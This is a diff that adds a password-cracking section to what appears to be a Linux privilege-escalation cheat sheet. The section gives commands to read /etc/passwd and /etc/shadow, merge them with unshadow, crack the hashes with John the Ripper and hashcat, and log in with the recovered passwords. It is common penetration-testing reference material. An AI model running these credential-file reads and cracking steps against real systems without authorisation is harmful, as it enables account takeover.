@@ -16,7 +16,8 @@
 8. [PATH Hijacking](#-path-hijacking)
 9. [NFS Privilege Escalation](#-nfs-privilege-escalation)
 10. [SSH Keys & Credentials](#-ssh-keys--credentials)
-11. [References](#-references)
+11. [Password Cracking (unshadow + john + hashcat)](#-password-cracking-unshadow--john--hashcat)
+12. [References](#-references)
 
 ---
 
@@ -363,6 +364,109 @@ chmod 600 id_rsa
 ssh -i id_rsa user@target
 ```
 → Access to a higher-privileged account.
+
+---
+
+## 🔓 Password Cracking (unshadow + john + hashcat)
+
+**Idea:** once you've obtained `/etc/passwd` and `/etc/shadow` (via a readable file, backup, SUID abuse, or a full backup archive), you can combine them and attempt to recover plaintext passwords offline.
+
+### 1. Gather the Files
+
+```bash
+cat /etc/passwd
+cat /etc/shadow
+```
+
+Copy both to your attacking machine if needed (via `scp`, a web server, netcat, etc.).
+
+### 2. Combine with `unshadow`
+
+`unshadow` merges `passwd` and `shadow` into a single format John the Ripper can parse:
+
+```bash
+unshadow passwd shadow > hashes.txt
+```
+
+### 3. Crack with John the Ripper
+
+**Basic run (default wordlist/rules):**
+```bash
+john hashes.txt
+```
+
+**With a specific wordlist (e.g. rockyou.txt):**
+```bash
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+```
+
+**Show cracked results:**
+```bash
+john --show hashes.txt
+```
+
+**Resume an interrupted session:**
+```bash
+john --restore
+```
+
+### 4. Alternative: Cracking with Hashcat
+
+If you only have the shadow hash (no need to `unshadow`), identify the hash type first:
+
+```bash
+hashcat --example-hashes | grep -A5 -i "sha512crypt"
+```
+
+Common shadow hash mode: **1800** (sha512crypt, `$6$`).
+
+```bash
+hashcat -m 1800 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
+```
+
+Show cracked passwords:
+```bash
+hashcat -m 1800 hash.txt --show
+```
+
+### 5. Identifying Hash Types
+
+If unsure what hash format you're dealing with:
+
+```bash
+hashid '$6$examplehash'
+```
+
+or
+
+```bash
+hash-identifier
+```
+
+Common shadow prefixes:
+
+| Prefix | Algorithm |
+|---|---|
+| `$1$` | MD5 |
+| `$2a$` / `$2y$` | Bcrypt |
+| `$5$` | SHA-256 |
+| `$6$` | SHA-512 |
+
+### 6. Using Cracked Credentials
+
+Once a password is recovered:
+```bash
+su <username>
+```
+or, if SSH is exposed:
+```bash
+ssh <username>@target
+```
+
+> 💡 **Tips**
+> - Always try the cracked user's password with `sudo -l` — password reuse across accounts is common.
+> - Keep a `potfile` (John/Hashcat do this by default) so you never re-crack the same hash twice.
+> - If `rockyou.txt` fails, try rule-based attacks (`--rules` in John) or custom wordlists built with `cewl` from target-specific content.
 
 ---
 
